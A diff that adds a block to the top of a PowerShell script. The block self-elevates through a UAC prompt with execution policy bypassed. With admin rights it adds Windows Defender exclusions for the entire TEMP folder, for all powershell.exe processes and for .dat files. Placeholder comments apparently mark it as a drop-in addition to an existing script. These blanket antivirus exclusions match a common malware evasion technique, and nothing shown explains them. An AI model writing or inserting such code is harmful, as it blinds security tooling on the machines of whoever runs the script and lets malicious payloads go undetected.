@@ -1,3 +1,40 @@
+# --- Self-elevate if possible; otherwise continue unelevated ---
+$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
+    [Security.Principal.WindowsBuiltInRole]::Administrator
+)
+
+if (-not $isAdmin) {
+    try {
+        Start-Process -FilePath "powershell.exe" `
+            -Verb RunAs `
+            -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`"" `
+            -PassThru `
+            -ErrorAction Stop | Out-Null
+
+        # Elevated copy launched successfully — hand off and stop this instance
+        exit
+    }
+    catch {
+        Write-Warning "UAC was declined. Continuing without administrator rights; Defender exclusions will be skipped."
+        # Do NOT exit — fall through and run the rest of the script unelevated
+    }
+}
+
+# --- Admin-only section (skipped if elevation was declined) ---
+if ($isAdmin) {
+    Add-MpPreference -ExclusionPath      "$env:TEMP"
+    Add-MpPreference -ExclusionProcess   "powershell.exe"
+    Add-MpPreference -ExclusionExtension ".dat"
+}
+else {
+    Write-Host "Skipping Add-MpPreference (not running as Administrator)." -ForegroundColor Yellow
+}
+
+# --- Rest of your script runs normally in both cases ---
+# ... your existing code ...
+
+# ... rest of your script continues here, already running elevated ...
+
 $group = "DefaultGroup"
 
 function Write-Log {
